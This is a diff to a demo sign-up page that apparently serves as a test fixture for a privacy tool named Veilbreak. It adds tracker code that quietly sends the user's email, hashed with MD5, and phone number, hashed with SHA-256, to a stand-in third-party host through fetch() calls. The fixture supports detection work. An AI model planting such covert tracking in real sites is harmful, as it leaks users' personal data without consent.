@@ -25,6 +25,7 @@
     <form onsubmit="event.preventDefault(); alert('Signed up (demo)');">
       <input type="text" name="name" placeholder="Your name">
       <input type="email" name="email" placeholder="Your email">
+      <input type="tel" name="phone" placeholder="Mobile number">
       <button>Sign up</button>
     </form>
   </div>
@@ -50,6 +51,7 @@
     }
   </script>
 
+  <script src="md5.js"></script>
   <script>
     // ---- The "tracker" (this is the bad part we want Veilbreak to catch) ----
     // It lives on a different host (localhost instead of 127.0.0.1), so to the browser it is a third party.
@@ -69,6 +71,15 @@
       fetch(`${TRACKER}/collect?u=${btoa(email)}`, { mode: 'no-cors' });
       // 3. Plain text, inside a POST body
       fetch(`${TRACKER}/track`, { method: 'POST', mode: 'no-cors', body: JSON.stringify({ email }) });
+      // 4. Hidden as an MD5 fingerprint (an old hash many trackers still use)
+      fetch(`${TRACKER}/md5?e=${md5(email)}`, { mode: 'no-cors' });
+    });
+
+    // The phone number leaks too: SHA-256 of the number with the country code (91), like ad "matching" tools do.
+    document.querySelector('input[type=tel]').addEventListener('change', async (event) => {
+      const digits = event.target.value.replace(/\D/g, '');
+      if (digits.length < 10) return;
+      fetch(`${TRACKER}/pixel?ph=${await sha256('91' + digits)}`, { mode: 'no-cors' });
     });
   </script>
 </body>
